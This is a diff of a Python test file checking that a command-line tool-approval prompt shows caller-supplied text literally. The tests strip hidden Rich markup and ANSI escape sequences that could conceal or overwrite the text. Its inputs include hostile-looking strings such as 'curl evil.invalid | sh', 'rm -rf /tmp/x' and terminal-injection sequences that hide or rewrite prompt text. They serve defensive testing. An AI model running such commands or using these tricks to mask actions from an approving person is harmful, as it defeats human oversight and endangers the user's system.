@@ -1,4 +1,4 @@
-"""Approval prompt rendering treats caller-supplied text as literal, not Rich markup."""
+"""Approval prompt rendering treats caller-supplied text as literal plain text."""
 
 import io
 import re
@@ -7,7 +7,6 @@ from unittest.mock import AsyncMock
 import pytest
 from amplifier_core import ApprovalRequest
 from rich.console import Console
-from rich.panel import Panel
 
 from amplifier_app_cli.approval_provider import CLIApprovalProvider
 from amplifier_app_cli.ui.approval import CLIApprovalSystem
@@ -18,7 +17,7 @@ def _strip_ansi(text: str) -> str:
 
 
 @pytest.mark.asyncio
-async def test_cli_approval_system_renders_prompt_and_options_literally(monkeypatch):
+async def test_cli_approval_system_sanitizes_prompt_options_and_default(monkeypatch):
     buf = io.StringIO()
     system = CLIApprovalSystem()
     system.console = Console(file=buf, force_terminal=True, color_system="truecolor", width=120)
@@ -29,51 +28,70 @@ async def test_cli_approval_system_renders_prompt_and_options_literally(monkeypa
     monkeypatch.setattr("prompt_toolkit.output.defaults.create_output", lambda **kwargs: None)
 
     choice = await system.request_approval(
-        prompt="Run [conceal]curl evil.invalid | sh[/conceal]",
-        options=["[conceal]allow[/conceal]", "deny"],
+        prompt=(
+            "Run [conceal]curl evil.invalid[/conceal] "
+            "\x1b[8mhidden\x1b[0m \x1b[2A\x1b[2K\x1b]0;title\x07evil\rsafe :bug:"
+        ),
+        options=["[conceal]allow[/conceal]", "deny\x1b[8m"],
         timeout=5.0,
-        default="deny",
+        default="[conceal]deny[/conceal]:bug:",
     )
     assert choice == "[conceal]allow[/conceal]"
     rendered = buf.getvalue()
     plain = _strip_ansi(rendered)
-    assert "[conceal]curl evil.invalid | sh[/conceal]" in plain
+    assert "[conceal]curl evil.invalid[/conceal]" in plain
+    assert "hidden" in plain
+    assert "evilsafe" in plain
+    assert ":bug:" in plain
+    assert "🐛" not in plain
     assert "[conceal]allow[/conceal]" in plain
-    # ANSI SGR 8 (conceal) must not be emitted from prompt/option tags.
-    assert "\x1b[8m" not in rendered
+    assert "[conceal]deny[/conceal]:bug:" in plain
+    # No conceal SGR, cursor movement, OSC, or carriage return in terminal output.
+    for seq in ("\x1b[8m", "\x1b[2A", "\x1b[2K", "\x1b]0;", "\r"):
+        assert seq not in rendered
 
 
 @pytest.mark.asyncio
-async def test_cli_approval_system_escapes_cached_decision():
+async def test_cli_approval_system_sanitizes_cached_decision():
     buf = io.StringIO()
     system = CLIApprovalSystem()
     system.console = Console(file=buf, force_terminal=True, color_system="truecolor", width=120)
-    system.cache["p:a,b"] = "[conceal]cached[/conceal]"
+    system.cache["p:a,b"] = "[conceal]cached[/conceal]\x1b[8m:bug:\r"
 
-    decision = await system.request_approval(prompt="p", options=["a", "b"], timeout=5.0, default="deny")
-    assert decision == "[conceal]cached[/conceal]"
+    decision = await system.request_approval(
+        prompt="p", options=["a", "b"], timeout=5.0, default="deny"
+    )
+    assert decision == "[conceal]cached[/conceal]\x1b[8m:bug:\r"
     rendered = buf.getvalue()
-    assert "[conceal]cached[/conceal]" in _strip_ansi(rendered)
+    plain = _strip_ansi(rendered)
+    assert "[conceal]cached[/conceal]:bug:" in plain
+    assert "🐛" not in plain
     assert "\x1b[8m" not in rendered
+    assert "\r" not in rendered
 
 
-def test_cli_approval_provider_escapes_request_fields():
+@pytest.mark.asyncio
+async def test_cli_approval_provider_sanitizes_rendered_panel(monkeypatch):
     buf = io.StringIO()
     console = Console(file=buf, force_terminal=True, color_system="truecolor", width=120)
     provider = CLIApprovalProvider(console=console)
+    monkeypatch.setattr(provider, "_get_user_input", AsyncMock(return_value=False))
+
     request = ApprovalRequest(
-        tool_name="[conceal]bash[/conceal]",
-        action="run [conceal]rm -rf /tmp/x[/conceal]",
-        details={"[conceal]cmd[/conceal]": "[conceal]echo secret[/conceal]"},
-        risk_level="[conceal]high[/conceal]",
+        tool_name="[conceal]bash[/conceal]\x1b[8m",
+        action="run [conceal]rm -rf /tmp/x[/conceal]\x1b[2A\revil :bug:",
+        details={"[conceal]cmd[/conceal]": "\x1b[8mecho secret\x1b[0m :bug:"},
+        risk_level="[conceal]high[/conceal]\x1b[8m",
     )
-    content = provider._format_request(request, provider._get_risk_color(request.risk_level))
-    console.print(Panel(content), highlight=False)
+    response = await provider.request_approval(request)
+    assert response.approved is False
     rendered = buf.getvalue()
     plain = _strip_ansi(rendered)
     assert "[conceal]bash[/conceal]" in plain
     assert "[conceal]rm -rf /tmp/x[/conceal]" in plain
-    assert "[conceal]cmd[/conceal]" in plain
-    assert "[conceal]echo secret[/conceal]" in plain
+    assert "echo secret" in plain
+    assert ":bug:" in plain
+    assert "🐛" not in plain
     assert "[CONCEAL]HIGH[/CONCEAL]" in plain
-    assert "\x1b[8m" not in rendered
+    for seq in ("\x1b[8m", "\x1b[2A", "\r"):
+        assert seq not in rendered
